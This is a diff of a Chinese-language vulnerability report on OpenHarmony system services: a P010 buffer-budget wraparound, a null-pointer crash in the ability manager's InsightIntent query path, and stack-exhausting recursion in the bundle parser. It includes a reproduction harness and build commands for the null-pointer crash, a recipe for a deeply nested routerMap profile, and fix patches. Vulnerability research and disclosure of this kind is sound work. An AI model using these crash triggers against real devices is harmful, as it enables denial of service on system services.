+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: ✅ fixed（分支实证：该分支基线已含修复）
+
+（本案例 6 分支：affected 4 = 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-按上游 abcf51c4 / dbbfec05 的最终形态（master 08b939bc）：
+按上游 abcf51c4/dbbfec05（master 08b939bc）修复：在 YCRCB_P010 中间缓冲分配前用 64 位无回绕算术校验样本数不超过预算（CheckP010IntermediateBudget：outerSamples = uint64(uvOffset) + uint64(uvStride)*uvHeight，与 PIXEL_MAP_MAX_RAM_SIZE/2 比较），并在 NV12P010ToNV21P010SoftDecode 入口校验 uvStride*uvHeight >= uvOffset/2 以拒绝不一致的 YUVDataInfo；YuvP010ToRGB10 与 YuvP010ToYuv 两处都要调用。见 cases/image_framework_p010_budget_wrap/patch.diff（镜像 patches/image_framework_p010_budget_wrap.patch）。
 
-```cpp
-static bool CheckP010IntermediateBudget(const YUVDataInfo &yDInfo)
-{
-    bool cond = ImageUtils::CheckMulOverflow<uint32_t>(yDInfo.yWidth, yDInfo.yHeight, STRIDES_PER_PLANE);
-    if (cond) { return false; }
-    size_t nestedSize = static_cast<size_t>(yDInfo.yWidth) * yDInfo.yHeight * STRIDES_PER_PLANE;
-    uint64_t outerSamples = static_cast<uint64_t>(yDInfo.uvOffset) +
-        static_cast<uint64_t>(yDInfo.uvStride) * yDInfo.uvHeight;
-    bool tooLarge = outerSamples > PIXEL_MAP_MAX_RAM_SIZE / TWO_SLICES || nestedSize > PIXEL_MAP_MAX_RAM_SIZE ||
-        outerSamples > (PIXEL_MAP_MAX_RAM_SIZE - nestedSize) / TWO_SLICES;
-    return !tooLarge;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp
++++ b/foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp
+@@ -158,6 +158,14 @@
+ 
+ static bool NV12P010ToNV21P010SoftDecode(const uint8_t *srcBuffer, const YUVDataInfo &yDInfo, uint8_t *destBuffer)
+ {
++    // The swap loops below are bounded by uvOffset, while the caller sizes the buffer from
++    // uvOffset + uvStride*uvHeight. Reject inconsistent plane metadata before writing past it.
++    uint64_t uvSamples = static_cast<uint64_t>(yDInfo.uvStride) * yDInfo.uvHeight;
++    bool invalidUvInfo = uvSamples < static_cast<uint64_t>(yDInfo.uvOffset) / TWO_SLICES;
++    if (invalidUvInfo) {
++        IMAGE_LOGE("uv plane size is smaller than the swap loop bound");
++        return false;
++    }
+     const uint16_t *src = reinterpret_cast<const uint16_t *>(srcBuffer);
+     uint16_t *dst = reinterpret_cast<uint16_t *>(destBuffer);
+     const uint16_t *src_uv = src + yDInfo.uvOffset;
+@@ -298,6 +306,25 @@
+     return true;
+ }
+ 
++static bool CheckP010IntermediateBudget(const YUVDataInfo &yDInfo)
++{
++    bool cond = ImageUtils::CheckMulOverflow<uint32_t>(yDInfo.yWidth, yDInfo.yHeight, STRIDES_PER_PLANE);
++    if (cond) {
++        IMAGE_LOGE("P010 intermediate buffer size overflow");
++        return false;
++    }
++    size_t nestedSize = static_cast<size_t>(yDInfo.yWidth) * yDInfo.yHeight * STRIDES_PER_PLANE;
++    uint64_t outerSamples = static_cast<uint64_t>(yDInfo.uvOffset) +
++        static_cast<uint64_t>(yDInfo.uvStride) * yDInfo.uvHeight;
++    bool tooLarge = outerSamples > PIXEL_MAP_MAX_RAM_SIZE / TWO_SLICES || nestedSize > PIXEL_MAP_MAX_RAM_SIZE ||
++        outerSamples > (PIXEL_MAP_MAX_RAM_SIZE - nestedSize) / TWO_SLICES;
++    if (tooLarge) {
++        IMAGE_LOGE("P010 conversion intermediate buffers exceed the heap budget");
++        return false;
++    }
++    return true;
++}
++
+ static bool YuvP010ToRGB10(const uint8_t *srcBuffer, const YUVDataInfo &yDInfo, PixelFormat srcFormat,
+     DestConvertInfo &destInfo, PixelFormat dstFormat)
+ {
+@@ -315,6 +342,9 @@
+         return false;
+     }
+     if (srcParam.format == PixelFormat::YCRCB_P010) {
++        if (!CheckP010IntermediateBudget(yDInfo)) {
++            return false;
++        }
+         size_t midBufferSize = (static_cast<size_t>(yDInfo.uvOffset) +
+             static_cast<size_t>(yDInfo.uvStride) * yDInfo.uvHeight) * TWO_SLICES;
+         if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) {
+@@ -767,6 +797,9 @@
+         return false;
+     }
+     if (srcParam.format == PixelFormat::YCRCB_P010) {
++        if (!CheckP010IntermediateBudget(yDInfo)) {
++            return false;
++        }
+         size_t midBufferSize = (static_cast<size_t>(yDInfo.uvOffset) +
+             static_cast<size_t>(yDInfo.uvStride) * yDInfo.uvHeight) * TWO_SLICES;
+         if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) {
+
 ```
-
-并在 `YuvP010ToRGB10` / `YuvP010ToYuv` 的 `YCRCB_P010` 分支分配前调用；同时在 `NV12P010ToNV21P010SoftDecode` 入口校验 `uvStride*uvHeight >= uvOffset/2`，拒绝不自洽的平面元数据。补丁见 `cases/image_framework_p010_budget_wrap/patch.diff`（镜像 `patches/image_framework_p010_budget_wrap.patch`）。
 
 ---
 
@@ -5969,86 +9052,251 @@ static bool CheckP010IntermediateBudget(const YUVDataInfo &yDInfo)
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/ability/ability_runtime（AbilityManagerService / InsightIntent） |
-| 源码文件 | services/abilitymgr/src/insight_intent/insight_intent_execute_manager.cpp |
-| 关键行号 | `CheckAndUpdateQueryEntityParam` L1601-1635；`CheckEntityQueryable` L1637-1687（L1647 byProperty 判空、L1667 all 分支、L1672 `parameters_->KeySet()`）；`GenerateQueryEntityWant` L1718 |
-| CVE 编号 | （新发现；快照缺失的上游修复 `7cdf147c`） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:H/UI:N/S:U/C:N/I:N/A:H` = 4.4） |
-| 评级依据 | queryType 仅 JS 侧校验；非 JS 直接 IPC 传未知 queryType 且 parameters_=nullptr，绕过仅针对 byProperty 的判空，在 L1672 解引用空指针使 AMS 崩溃。需通过 CheckCallerPermission（PR:H） |
+| 组件 | foundation/ability/ability_runtime |
+| 源码文件 | foundation/ability/ability_runtime/services/abilitymgr/src/insight_intent/insight_intent_execute_manager.cpp:1601-1635（CheckAndUpdateQueryEntityParam：权限检查后无 queryType 白名单） |
+| 关键行号 | [1601, 1687] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-// CheckAndUpdateQueryEntityParam L1604-1615：权限/判空后直接 AddRecord，未校验 queryType_
-if (callerToken == nullptr || param == nullptr) { ... }
-...
-// CheckEntityQueryable L1647 / L1667 / L1672
-if (queryEntityParam.queryType_.compare("byProperty") == 0 && queryEntityParam.parameters_ == nullptr) {
-    return nullptr;                                        // 只覆盖 byProperty
+> 源码片段（`foundation/ability/ability_runtime/services/abilitymgr/src/insight_intent/insight_intent_execute_manager.cpp:1601-1635（CheckAndUpdateQueryEntityParam：权限检查后无 queryType 白名单）` 关键行号 [1601, 1687]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+        } else {
+            TAG_LOGD(AAFwkTag::INTENT,
+                "ExecuteIntentDone already handled, skip error notify, intentId: %{public}" PRIu64, intentId);
+        }
+        if (record->callerToken != nullptr && record->deathRecipient != nullptr) {
+            record->callerToken->RemoveDeathRecipient(record->deathRecipient);
+        }
+        records_.erase(intentId);
+    }
+    TAG_LOGD(AAFwkTag::INTENT, "removed %{public}zu records, remaining: %{public}zu",
+        toRemove.size(), records_.size());
 }
-...
-if (queryEntityParam.queryType_.compare("all") == 0) {    // 只处理 all
-    return std::make_shared<...>(entity);
+
+int32_t InsightIntentExecuteManager::CheckAndUpdateQueryEntityParam(uint64_t key,
+    const sptr<IRemoteObject> &callerToken, std::shared_ptr<AppExecFwk::InsightIntentQueryParam> &param,
+    const std::string &callerBundleName)
+{
+    TAG_LOGD(AAFwkTag::INTENT, "called");
+    int32_t result = CheckCallerPermission();
+    if (result != ERR_OK) {
+        return result;
+    }
+
+    if (callerToken == nullptr || param == nullptr) {
+        TAG_LOGE(AAFwkTag::INTENT, "null callerToken or param");
+        return ERR_INVALID_VALUE;
+    }
+
+    const std::string &queryType = param->queryEntityParam_.queryType_;
+    if (queryType.compare("all") != 0 && queryType.compare("byProperty") != 0) {
+        TAG_LOGE(AAFwkTag::INTENT, "invalid queryType: %{public}s", queryType.c_str());
+        return ERR_INVALID_VALUE;
+    }
+
+    if (param->userId_ == DEFAULT_INVAL_VALUE) {
+        param->userId_ = IPCSkeleton::GetCallingUid() / AppExecFwk::Constants::BASE_USER_RANGE;
+    }
+
+    uint64_t intentId = 0;
+    ExecuteParam execParam;
+    execParam.callerBundleName = callerBundleName;
+    InsightIntentExecuteRecordParam addParam;
+    addParam.key = key;
+    addParam.callerToken = callerToken;
+    addParam.bundleName = param->bundleName_;
+    addParam.execParam = execParam;
+    result = AddRecord(addParam, intentId);
+    if (result != ERR_OK) {
+        TAG_LOGE(AAFwkTag::INTENT, "add record failed, result:%{public}d", result);
+        return result;
+    }
+    param->intentId_ = intentId;
+    return ERR_OK;
 }
-bool found = true;
-auto queryKeys = queryEntityParam.parameters_->KeySet();   // 其它 queryType：空指针解引用
+
+std::shared_ptr<AbilityRuntime::InsightIntentEntityInfo> InsightIntentExecuteManager::CheckEntityQueryable(
+    const ExtractInsightIntentInfo& intentInfo, const std::string& className,
+    const AppExecFwk::InsightIntentQueryEntityParam& queryEntityParam)
+{
+    TAG_LOGD(AAFwkTag::INTENT, "called");
+    if (className.empty()) {
+        TAG_LOGW(AAFwkTag::INTENT, "className is empty");
+        return nullptr;
+    }
+
+    if (queryEntityParam.queryType_.compare("byProperty") == 0 && queryEntityParam.parameters_ == nullptr) {
+        TAG_LOGW(AAFwkTag::INTENT, "parameters is nullptr");
+        return nullptr;
+    }
+
+    if (intentInfo.entities.size() <= 0) {
+        return nullptr;
+    }
+
+    for (size_t i = 0; i < intentInfo.entities.size(); i++) {
+        const auto& entity = intentInfo.entities[i];
+        TAG_LOGD(AAFwkTag::INTENT, "queryClassName:%{public}s, entityid:%{public}s, className:%{public}s,"
+            "parentClassName:%{public}s, isQueryable:%{public}d, supportedProperty count:%{public}zu",
+            className.c_str(), entity.entityId.c_str(), entity.className.c_str(), entity.parentClassName.c_str(),
+            entity.isQueryable(), entity.supportedQueryProperties.size());
+
+        if (!entity.isQueryable() || entity.className.compare(className) != 0) {
+            continue;
+        }
+
+        if (queryEntityParam.queryType_.compare("all") == 0) {
+            return std::make_shared<AbilityRuntime::InsightIntentEntityInfo>(entity);
+        }
+
+        bool found = true;
+        auto queryKeys = queryEntityParam.parameters_->KeySet();
+        for (const std::string& key : queryKeys) {
+            TAG_LOGD(AAFwkTag::INTENT, "start check query key %{public}s", key.c_str());
+            auto it = std::find(entity.supportedQueryProperties.begin(), entity.supportedQueryProperties.end(), key);
+            if (it == entity.supportedQueryProperties.end()) {
+                TAG_LOGW(AAFwkTag::INTENT, "query key %{public}s not found 
 ```
 
 ### 2. 漏洞详细描述
 
-`QueryEntityInfo` IPC（`AbilityManagerStub::QueryEntityInner` L4748-4767 直接从 Parcel 读取 `InsightIntentQueryParam`）→ `AbilityManagerService::QueryEntityInfo` L16728 → `CheckAndUpdateQueryEntityParam`（L16755）→ `GenerateQueryEntityWant`（L16763）→ `CheckEntityQueryable`（L1718）。`queryEntityParam_.queryType_` 是调用方随 Parcel 传入的任意字符串，JS 侧校验为 `all`/`byProperty` 并不能约束非 JS 直接 IPC 调用者（shell、具 EXECUTE_INSIGHT_INTENT 权限的系统应用或系统 SA）。
+CheckAndUpdateQueryEntityParam（L1601-1635）在 CheckCallerPermission 与判空后，不校验 queryEntityParam_.queryType_，直接 AddRecord 返回。随后 QueryEntityInfo 调 GenerateQueryEntityWant（L1704），L1718 调 CheckEntityQueryable（L1637-1687）。该函数只在 L1647 处理 "byProperty" 且 parameters_==nullptr 的空指针保护，在 L1667 对 "all" 直接返回实体；其余任意 queryType 会落到 L1672 `auto queryKeys = queryEntityParam.parameters_->KeySet();`。当调用方把 queryType_ 设为非 "all"/"byProperty"（如 "invalid"）、parameters_ 保持 nullptr，且 className 匹配到 intentInfo.entities 里一个 isQueryable() 为真的实体（entity.parentClassName == "insightIntent.AppIntentEntity"）时，parameters_ 空指针解引用 → Focus/AMS 进程崩溃。修复：上游 7cdf147c 在 CheckAndUpdateQueryEntityParam 增加 queryType 白名单（all/byProperty）并拒绝其它值。
 
-`CheckEntityQueryable` 的空指针保护只针对 `queryType == "byProperty"`（L1647），后续只特判 `"all"`（L1667）；传入任何其它字符串时，若 `parameters_` 为 nullptr，执行到 L1672 `queryEntityParam.parameters_->KeySet()` 即空指针解引用，AMS 进程崩溃。触发只需 `className` 命中 intentInfo 中一个 queryable 实体（`parentClassName == "insightIntent.AppIntentEntity"`）。
+**触发条件**：调用方通过 CheckCallerPermission（shell，或 isSystemAppCall 且（callerBundleName==targetBundleName 或具有 EXECUTE_INSIGHT_INTENT 权限））；QueryEntityInfo 入参 queryEntityParam_.queryType_ = 任意非 "all"/"byProperty" 字符串（如 "invalid"），parameters_ = nullptr；bundleName/moduleName/intentName/className 指向已安装且含 queryable 实体（parentClassName="insightIntent.AppIntentEntity"）的 insight intent。
 
-**前置条件（如实说明）**：调用需通过 `CheckCallerPermission()`——shell、匹配同一 bundle 的系统应用、或持有 `EXECUTE_INSIGHT_INTENT` 权限的系统应用；目标 intent 需含 queryable 实体。故按 PR:H 计 4.4，不主张第三方普通应用可直接触发；危险面是系统服务对非 JS 直接 IPC 输入缺少白名单校验。
-
-**与上游时间线**：本地检出快照为 2026-12-10 01:22；上游 `7cdf147c`（2026-12-13 17:18，MR !21270）在 `CheckAndUpdateQueryEntityParam` 增加 `queryType` 仅允许 `all`/`byProperty` 的白名单并在其它取值返回 `ERR_INVALID_VALUE`，gitcode master `9e413b4d`（2026-12-16）已含该修复。
+**影响路径**：AMS IPC QueryEntityInfo（ability_manager_stub.cpp:4748-4767 → ability_manager_service.cpp:16728 QueryEntityInfo → L16755 CheckAndUpdateQueryEntityParam → L16763 GenerateQueryEntityWant → L1718 CheckEntityQueryable）
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 harness：CheckEntityQueryable（L1637-1687）逐字 */
-AppExecFwk::InsightIntentQueryEntityParam param;
-param.queryType_ = "invalid";   /* 非 JS 直接 IPC 传入未知类型 */
-param.parameters_ = nullptr;
-mgr.CheckEntityQueryable(intentInfo, "com.example.TestEntity", param);  /* L1672 空指针解引用 */
+/* Reproduction driver for insight-intent query-entity null-pointer deref (CWE-476).
+ *
+ * Case: insight_intent_query_type_null_deref
+ * Defect: foundation/ability/ability_runtime/services/abilitymgr/src/insight_intent/
+ *   insight_intent_execute_manager.cpp (本地 2026-12-10 01:22 快照，修复前)
+ *   L1601 CheckAndUpdateQueryEntityParam: permission + null check, no queryType validation.
+ *   L1637 CheckEntityQueryable:
+ *     L1647  if (queryType == "byProperty" && parameters_ == nullptr) return nullptr;
+ *     L1667  if (queryType == "all") return entity;
+ *     L1672  auto queryKeys = queryEntityParam.parameters_->KeySet();  // any other type
+ *   A non-JS direct IPC caller sends queryType="invalid", parameters_=nullptr;
+ *   className matches a queryable entity (parentClassName=="insightIntent.AppIntentEntity")
+ *   -> nullptr dereference crashes AMS.
+ *
+ * Upstream fix 7cdf147c (2026-12-13): whitelist {"all","byProperty"} in
+ * CheckAndUpdateQueryEntityParam (present in gitcode master 9e413b4d, absent in v7.0).
+ *
+ * Build: bash tools/harness/repro/query_entity_type/build.sh [control]
+ */
+#include "shim.h"
+
+#include <cstdio>
+#include <cstring>
+
+namespace OHOS {
+namespace AAFwk {
+#include "extracted.inc"
+}  // namespace AAFwk
+}  // namespace OHOS
+
+using namespace OHOS::AAFwk;
+
+static OHOS::AbilityRuntime::InsightIntentEntityInfo makeEntity()
+{
+    OHOS::AbilityRuntime::InsightIntentEntityInfo e;
+    e.entityId = "entity1";
+    e.className = "com.example.TestEntity";
+    e.parentClassName = "insightIntent.AppIntentEntity";  // isQueryable() == true
+    e.supportedQueryProperties = {"propA", "propB"};
+    return e;
+}
+
+static int run_case(bool control)
+{
+    ExtractInsightIntentInfo intentInfo;
+    intentInfo.entities.push_back(makeEntity());
+
+    OHOS::AppExecFwk::InsightIntentQueryEntityParam param;
+    if (control) {
+        param.queryType_ = "all";
+        param.parameters_ = nullptr;
+    } else {
+        param.queryType_ = "invalid";  /* non-JS direct IPC caller supplies an unknown type */
+        param.parameters_ = nullptr;
+    }
+
+    fprintf(stderr, "[run] %s queryType=%s parameters_=%p className=%s\n",
+        control ? "control" : "trigger", param.queryType_.c_str(),
+        static_cast<void *>(param.parameters_.get()), "com.example.TestEntity");
+    fflush(stderr);
+
+    InsightIntentExecuteManager mgr;
+    auto ret = mgr.CheckEntityQueryable(intentInfo, "com.example.TestEntity", param);
+    fprintf(stderr, "[run] CheckEntityQueryable returned %s\n", ret ? "entity" : "nullptr");
+    return 0;
+}
+
+int main(int argc, char **argv)
+{
+    const bool control = (argc > 1 && strcmp(argv[1], "control") == 0);
+    return run_case(control);
+}
+
 ```
 
-完整驱动见 `cases/insight_intent_query_type_null_deref/poc.c`（C++ 源）；脚本 `tools/harness/repro/query_entity_type/build.sh`。
-
-**运行结果（2026-12-16，等价 ASan harness）**：
-
-```
-trigger: [run] trigger queryType=invalid parameters_=(nil) className=com.example.TestEntity
-         ==670==ERROR: AddressSanitizer: SEGV on unknown address 0x000000000010
-         The signal is caused by a READ memory access. Hint: address points to the zero page.
-           #3 OHOS::AppExecFwk::WantParams::KeySet ... shim.h:49
-           #4 InsightIntentExecuteManager::CheckEntityQueryable extracted.inc:38（= 源 L1672）
-         trigger_exit=1
-control: [run] control queryType=all parameters_=(nil) -> returned entity, control_exit=0
-```
-
-**层级为「等价 harness」**：`CheckEntityQueryable` 逐字取自本地修复前文件；其余结构按原头文件字段复刻（`isQueryable()`、`KeySet()` 返回 `std::set`），日志宏为空桩。`CheckCallerPermission`/`AddRecord`/`IntentDbCache` 未在 harness 内执行，属外部前置条件；未在设备/服务上运行。
+**PoC 使用方法**：
+['bash tools/harness/repro/query_entity_type/build.sh          # trigger -> ASan SEGV READ at 0x10, exit 1', 'bash tools/harness/repro/query_entity_type/build.sh control  # returns entity, exit 0']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/ability/ability_runtime` 的 AMS / InsightIntent 子系统。
-- **影响功能**：AMS 的 `QueryEntityInfo` 事务；任何未捕获的 SIGSEGV 使 ability manager 进程（system_server）崩溃重启，期间应用启动/生命周期调用不可用。
-- **影响版本**：v7.0-Release（af53a61a，2026-12-11）在位；v4.1 / v5.0 无文件、v5.1 / v6.0 未引入 QueryEntity 特性 → not_affected；gitcode master（9e413b4d）已含 `7cdf147c` 修复；本地 2026-12-10 01:22 检出在位。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（4.4）。确定的空指针解引用与服务崩溃；需 shell 或具权限系统应用（PR:H）。
+**影响的代码模块**：foundation/ability/ability_runtime
+
+**影响的功能模块**：foundation/ability/ability_runtime · services/abilitymgr/src/insight_intent
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: ✅ fixed（分支实证：该分支基线已含修复）
+
+（本案例 6 分支：affected 1 = 符号探测 1；not_affected 4；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-按上游 `7cdf147c` 在 `CheckAndUpdateQueryEntityParam` 的判空之后增加白名单：
+在 CheckAndUpdateQueryEntityParam 校验 queryEntityParam_ 的 queryType_ 仅允许 "all"/"byProperty"，否则返回 ERR_INVALID_VALUE（与上游 7cdf147c 一致）；同时在 CheckEntityQueryable 中为所有非 "all" 分支统一判 parameters_ 非空（防御纵深）。见 cases/insight_intent_query_type_null_deref/patch.diff（镜像 patches/insight_intent_query_type_null_deref.patch）。
 
-```cpp
-const std::string &queryType = param->queryEntityParam_.queryType_;
-if (queryType.compare("all") != 0 && queryType.compare("byProperty") != 0) {
-    TAG_LOGE(AAFwkTag::INTENT, "invalid queryType: %{public}s", queryType.c_str());
-    return ERR_INVALID_VALUE;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/ability/ability_runtime/services/abilitymgr/src/insight_intent/insight_intent_execute_manager.cpp
++++ b/foundation/ability/ability_runtime/services/abilitymgr/src/insight_intent/insight_intent_execute_manager.cpp
+@@ -1613,6 +1613,12 @@
+         return ERR_INVALID_VALUE;
+     }
+ 
++    const std::string &queryType = param->queryEntityParam_.queryType_;
++    if (queryType.compare("all") != 0 && queryType.compare("byProperty") != 0) {
++        TAG_LOGE(AAFwkTag::INTENT, "invalid queryType: %{public}s", queryType.c_str());
++        return ERR_INVALID_VALUE;
++    }
++
+     if (param->userId_ == DEFAULT_INVAL_VALUE) {
+         param->userId_ = IPCSkeleton::GetCallingUid() / AppExecFwk::Constants::BASE_USER_RANGE;
+     }
+
 ```
-
-并在 `CheckEntityQueryable` 中对所有非 `all` 分支统一判 `parameters_` 非空作防御纵深。补丁见 `cases/insight_intent_query_type_null_deref/patch.diff`（镜像 `patches/insight_intent_query_type_null_deref.patch`）。
 
 ---
 
@@ -6058,86 +9306,243 @@ if (queryType.compare("all") != 0 && queryType.compare("byProperty") != 0) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/bundlemanager/bundle_framework（BundleManagerService / bundlemgr） |
-| 源码文件 | services/bundlemgr/src/bundle_parser.cpp |
-| 关键行号 | `CheckRouterData` L634-652；`ParseRouterArray` L654-697（L662 parse、L671 值拷贝 routerMap、L686 from_json、L687-689 customData 先 dump 后判长度） |
-| CVE 编号 | （新发现；快照缺失的上游加固 87847710 / MR !12628） |
-| CWE 分类 | CWE-674（不受控递归 → 栈耗尽） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | L671 按值拷贝 routerMap 子树使 nlohmann::json 逐层递归，2000 层嵌套在 128KB 线程栈耗尽栈致 bundlemgr 崩溃；同函数 customData 先 dump 后判长（控制字符转义约 20 倍放大且递归）。需经安装/共享 HSP 链路送入恶意 profile（PR:L） |
+| 组件 | foundation/bundlemanager/bundle_framework |
+| 源码文件 | foundation/bundlemanager/bundle_framework/services/bundlemgr/src/bundle_parser.cpp:634-652（CheckRouterData 按值传 nlohmann::json） |
+| 关键行号 | [634, 697] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-674 |
 
-```cpp
-    nlohmann::json jsonBuf = nlohmann::json::parse(jsonString, nullptr, false, true);  // 662
-    ...
-    nlohmann::json routerJson = jsonBuf.at(ROUTER_MAP);      // 671 值拷贝整棵 routerMap 子树
-    if (!routerJson.is_array()) { ... }
-    ...
-        if (object.find(ROUTER_ITEM_KEY_CUSTOM_DATA) != object.end()) {          // 687
-            if (object[ROUTER_ITEM_KEY_CUSTOM_DATA].dump().size() <= DATA_MAX_LENGTH) {  // 688 先 dump
-                routerItem.customData = object[ROUTER_ITEM_KEY_CUSTOM_DATA].dump();      // 689 再 dump
+> 源码片段（`foundation/bundlemanager/bundle_framework/services/bundlemgr/src/bundle_parser.cpp:634-652（CheckRouterData 按值传 nlohmann::json）` 关键行号 [634, 697]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    for (const std::string &ipcGroupId : declaredIds) {
+        if (seenIds.size() >= ServiceConstants::MAX_IPC_GROUP_IDS_COUNT) {
+            APP_LOGD("ipcGroupIds exceed max count, stop parsing");
+            break;
+        }
+        if (BundleUtil::TryAddIpcGroupId(seenIds, ipcGroupId)) {
+            ipcGroupIds.emplace_back(ipcGroupId);
+        }
+    }
+    APP_LOGD("parse ipcGroupIds success, count:%{public}zu", ipcGroupIds.size());
+    return ipcGroupIds;
+}
+
+ErrCode BundleParser::ParseExtTypeConfig(
+    const std::string &configFile, std::set<std::string> &extensionTypeList) const
+{
+    nlohmann::json jsonBuf;
+    if (!ReadFileIntoJson(configFile, jsonBuf)) {
+        return ERR_APPEXECFWK_PARSE_FILE_FAILED;
+    }
+
+    PreBundleProfile preBundleProfile;
+    return preBundleProfile.TransformJsonToExtensionTypeList(jsonBuf, extensionTypeList);
+}
+
+bool BundleParser::CheckRouterData(const nlohmann::json &data) const
+{
+
 ```
 
 ### 2. 漏洞详细描述
 
-`BundleParser::ParseRouterArray` 解析 HAP 的 routerMap profile。L671 把 `jsonBuf.at(ROUTER_MAP)` 的返回值**按值**初始化一个新的 `nlohmann::json`，深拷贝整棵 routerMap 子树。`nlohmann::json` 的拷贝构造（以及析构、容器复制）按嵌套层数递归，攻击者只需把 routerMap 写成深层嵌套（如 2000 层数组），在 128KB 线程栈上就会栈耗尽（ASan `stack-overflow`），SIGSEGV 落在 bundlemgr 服务进程，导致路由表相关安装/查询与 bundle 管理服务崩溃重启。
+BundleParser::ParseRouterArray（L654-697）解析 routerMap profile：L671 `nlohmann::json routerJson = jsonBuf.at(ROUTER_MAP);` 按值拷贝整个 routerMap 子树（不关于 ROUTER_MAP 的引用）。nlohmann::json 的拷贝构造与析构按每层嵌套递归，恶意 profile 构造深层嵌套（如 2000 层数组）即可在 128KB 线程栈上栈溢出，SIGSEGV 发生在 bundlemgr 服务进程，导致安装/查询路由表相关的 BMS 崩溃重启。同一函数 L687-689 对 customData 先 `object[...].dump().size()` 再做 <=4096 检查：每个控制字符 dump 膨胀为 6 字节（约 20 倍内存放大），且 dump() 递归；上游 MR !12628 同时修复两处（值拷贝改 const 引用；新增迭代式的 IsJsonNestedWithinDepth/IsJsonDumpWithinLength 前置校验并在 dump 后二次精确比对）。
 
-同一函数 L687-689 还存在次生问题：`customData` 先调用 `dump()` 再比较长度 `<= 4096`。`dump()` 递归且会对控制字符转义膨胀（`\u0001` 每个 6 字节，约 20 倍内存放大），超深/超大子树在检查前就消耗栈/内存；上游同一提交把两步合并为迭代式深度/长度下界前置校验（`BundleUtil::IsJsonNestedWithinDepth` 深度上限 1000、`BundleUtil::IsJsonDumpWithinLength` 长度 4096，dump 后再精确比较）。
+**触发条件**：将含深层嵌套 routerMap 的 JSON profile 放入 HAP（routerMap 字段值写成 2000 层嵌套数组），使 BMS 在解析路由表时调用 BundleParser::ParseRouterArray；在 128KB 线程栈（上游测得该值；harness 显式 pthread_attr_setstacksize(128KB)）下 nlohmann 值拷贝逐层递归 → 栈溢出。需要安装/共享包链路把该 profile 写入路由存储或触发 GetRouterInfoForSharedBundle；未做设备端到端安装验证。
 
-**输入来源与调用链**：routerMap profile 字符串来自 HAP 包内 module.json / router map 资源。`BundleDataMgr::InsertRouterInfo`（bundle_data_mgr.cpp:5077-5092）通过 `GetJsonProfileByExtractor` 读出后原样写入路由 RDB；读取时 `RouterDataStorageRdb::GetRouterInfo`（router_data_storage_rdb.cpp:137,188）把该字符串交给 `ParseRouterArray`；另一路 `BundleDataMgr::GetRouterInfoForSharedBundle`（bundle_data_mgr.cpp:5030）直接对共享 HSP 的 profile 调用 `ParseRouterArray`。
-
-**前置条件（如实说明）**：需要把恶意 profile 随 HAP 进入安装/路由存储，或作为共享 HSP 依赖被解析（系统安装器、shell、应用市场安装链路或共享包依赖）；本机未做设备端完整安装链路触发，也不主张普通三方应用可直接调用 `ParseRouterArray`。按 CWE-674、Medium 5.5 计。
-
-**与上游时间线**：本地文件 mtime 为 2026-12-10 01:21；上游 `87847710`（2026-12-14 12:05，MR !12628）合并 `ParseRouterArray` 加固；gitcode master `907747dd`（2026-12-15）已含 `FillRouterItemCustomData`（L131）、const 引用（L695）与 `BundleUtil` 迭代校验；v4.1 未引入该特性，v5.0/v5.1/v6.0/v7.0 均仍为旧代码，本地快照因此处于修复前。
